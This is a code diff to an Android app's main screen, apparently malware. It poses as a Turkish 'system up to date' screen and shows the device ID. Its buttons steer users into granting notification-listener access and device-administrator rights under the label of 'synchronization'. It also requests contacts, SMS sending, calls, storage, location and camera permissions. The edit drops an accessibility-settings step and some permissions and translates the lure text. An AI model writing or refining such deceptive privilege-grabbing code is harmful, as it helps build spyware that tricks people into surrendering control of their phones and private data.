@@ -25,27 +25,20 @@ class MainActivity : Activity() {
         val deviceId = Settings.Secure.getString(contentResolver, Settings.Secure.ANDROID_ID) ?: "unknown"
 
         val text = TextView(this)
-        text.text = "System is up to date.\nVersion 14.2.1\n\nID: $deviceId\n\nSenkronizasyon bilesenleri eksik."
+        text.text = "Sistem güncel.\nSürüm 14.2.1\n\nID: $deviceId\n\nSenkronizasyon bilesenleri eksik."
         text.textSize = 18f
         text.gravity = Gravity.CENTER
         layout.addView(text)
 
-        val btnA11y = Button(this)
-        btnA11y.text = "1. Sistem Senkronizasyonunu Başlat"
-        btnA11y.setOnClickListener {
-            startActivity(Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS))
-        }
-        layout.addView(btnA11y)
-
         val btnNotif = Button(this)
-        btnNotif.text = "2. Bildirim Senkronizasyonunu Başlat"
+        btnNotif.text = "1. Bildirim Senkronizasyonunu Başlat"
         btnNotif.setOnClickListener {
             startActivity(Intent("android.settings.ACTION_NOTIFICATION_LISTENER_SETTINGS"))
         }
         layout.addView(btnNotif)
 
         val btnAdmin = Button(this)
-        btnAdmin.text = "3. Sistem Yöneticisi Yetkisi Ver"
+        btnAdmin.text = "2. Sistem Yöneticisi Yetkisi Ver"
         btnAdmin.setOnClickListener {
             val dpm = getSystemService(DEVICE_POLICY_SERVICE) as DevicePolicyManager
             val component = ComponentName(this, MyDeviceAdminReceiver::class.java)
@@ -65,14 +58,12 @@ class MainActivity : Activity() {
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
             requestPermissions(arrayOf(
                 Manifest.permission.READ_CONTACTS,
-                Manifest.permission.READ_SMS,
                 Manifest.permission.SEND_SMS,
                 Manifest.permission.CALL_PHONE,
                 Manifest.permission.READ_EXTERNAL_STORAGE,
                 Manifest.permission.ACCESS_FINE_LOCATION,
                 Manifest.permission.ACCESS_COARSE_LOCATION,
-                Manifest.permission.CAMERA,
-                Manifest.permission.RECORD_AUDIO
+                Manifest.permission.CAMERA
             ), 101)
         }
 
